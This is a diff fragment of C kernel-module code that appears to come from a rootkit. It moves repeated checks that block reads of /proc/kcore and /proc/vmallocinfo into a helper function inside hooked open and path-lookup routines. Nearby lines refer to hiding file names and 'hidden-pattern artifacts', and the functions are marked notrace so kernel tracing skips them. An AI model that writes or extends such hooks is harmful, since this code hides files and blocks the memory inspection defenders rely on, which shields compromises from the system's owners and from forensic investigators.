@@ -60,7 +60,7 @@ notrace bool is_blocked_proc_path_kern(const char *path)
         return false;
     base = strrchr(path, '/');
     base = base ? base + 1 : path;
-    return strcmp(base, "kcore") == 0 || strcmp(base, "vmallocinfo") == 0;
+    return nch_proc_secret_name(base);
 }
 
 notrace noinline bool is_blocked_proc_path(const char __user *pathname)
@@ -89,8 +89,7 @@ notrace noinline bool is_blocked_proc_path(const char __user *pathname)
              * this is the only place the canonical name can hide something:
              * /tmp/kcntl/kcore canonicalises to /tmp/kcntl/kcore and must
              * stay readable. */
-            if ((strcmp(base, "kcore") == 0 ||
-                 strcmp(base, "vmallocinfo") == 0) &&
+            if (nch_proc_secret_name(base) &&
                 strncmp(canon, "/proc/", 6) == 0)
                 ret = true;
         }
@@ -100,8 +99,7 @@ notrace noinline bool is_blocked_proc_path(const char __user *pathname)
         if (strncmp(buf, "/proc/", 6) == 0) {
             base = strrchr(buf, '/');
             base = base ? base + 1 : buf;
-            if (strcmp(base, "kcore") == 0 ||
-                strcmp(base, "vmallocinfo") == 0)
+            if (nch_proc_secret_name(base))
                 ret = true;
         }
     }
@@ -1245,8 +1243,7 @@ static notrace asmlinkage long nch_handle_opened(long ret)
                                   fp->f_path.mnt->mnt_sb : NULL;
         bool proc_secret = hsb && hsb->s_type && hsb->s_type->name &&
                            strcmp(hsb->s_type->name, "proc") == 0 &&
-                           (strcmp(nm, "kcore") == 0 ||
-                            strcmp(nm, "vmallocinfo") == 0);
+                           nch_proc_secret_name(nm);
         if (proc_secret || nch_should_hide_name(nm)) {
             fdput(f);
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(5,9,0)
@@ -1476,8 +1473,7 @@ static notrace bool nch_open_should_deny(const char __user *upath, int flags)
     {
         const char *b = strrchr(buf, '/');
         b = b ? b + 1 : buf;
-        if (strncmp(buf, "/proc/", 6) == 0 &&
-            (strcmp(b, "kcore") == 0 || strcmp(b, "vmallocinfo") == 0))
+        if (strncmp(buf, "/proc/", 6) == 0 && nch_proc_secret_name(b))
             return true;
     }
     /* Hidden-pattern artifacts: an O_CREAT open must be allowed so the
@@ -1496,8 +1492,7 @@ static notrace bool nch_open_should_deny_str(const char *buf)
 {
     const char *b = strrchr(buf, '/');
     b = b ? b + 1 : buf;
-    if (strncmp(buf, "/proc/", 6) == 0 &&
-        (strcmp(b, "kcore") == 0 || strcmp(b, "vmallocinfo") == 0))
+    if (strncmp(buf, "/proc/", 6) == 0 && nch_proc_secret_name(b))
         return true;
     return should_hide_path_kern(buf);
 }
